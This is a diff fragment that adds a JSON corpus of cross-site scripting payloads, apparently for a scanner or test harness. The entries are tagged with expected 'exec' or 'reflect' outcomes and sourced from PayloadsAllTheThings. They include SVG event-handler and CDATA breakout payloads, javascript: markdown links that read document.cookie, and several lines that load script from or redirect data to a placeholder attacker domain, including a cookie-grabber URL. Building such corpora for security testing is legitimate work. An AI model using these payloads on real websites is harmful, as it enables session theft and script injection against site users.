+  "payload": "<animatetransform onbegin=\"alert('svg animatetransform onbegin')\"></animatetransform>",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "alert('svg script');",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(document.domain)\"/>",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<svg><desc><![CDATA[</desc><script>alert(1)</script>]]></svg>",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<svg><foreignObject><![CDATA[</foreignObject><script>alert(2)</script>]]></svg>",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<svg><title><![CDATA[</title><script>alert(3)</script>]]></svg>",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<svg width=\"200\" height=\"200\" xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\">",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<image xlink:href=\"http://10.10.10.10:9999/red_lightning_xss_full.svg\" height=\"200\" width=\"200\"/>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<use xlink:href=\"http://10.10.10.10:9999/red_lightning_xss_full.svg#lightning\"/>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<svg xmlns=\"http://www.w3.org/2000/svg\" xmlns:xlink=\"http://www.w3.org/1999/xlink\">",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<svg x=\"10\">",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<rect x=\"10\" y=\"10\" height=\"100\" width=\"100\" style=\"fill: #002654\"/>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<script type=\"text/javascript\">alert('sub-svg 1');</script>",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<svg x=\"200\">",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<rect x=\"10\" y=\"10\" height=\"100\" width=\"100\" style=\"fill: #ED2939\"/>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<script type=\"text/javascript\">alert('sub-svg 2');</script>",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "[a](javascript:prompt(document.cookie))",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "[a](j a v a s c r i p t:prompt(document.cookie))",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "[a](javascript:window.onerror=alert;throw%201)",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<!DOCTYPE html>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<head>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<style>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "background-image: url(\"data:image/jpg;base64,<\\/style><svg/onload=alert(document.domain)>\");",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "</style>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "</head>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<div>lol</div>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<input type=button value=\"Click Me\" id=\"btn\">",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\"url\": \"javascript:confirm('XSS')\",",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\"><script src=\"https://js.rip/[ATTACKER.DOMAIN.TLD]\"></script>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "\"><script src=//[ATTACKER.DOMAIN.TLD]></script>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<script>$.getScript(\"//[ATTACKER.DOMAIN.TLD]\")</script>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<script>document.location='http://[ATTACKER.DOMAIN.TLD]/XSS/grabber.php?c='+document.domain</script>",
+  "expect": "reflect",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\">",
+  "expect": "exec",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ }
+]
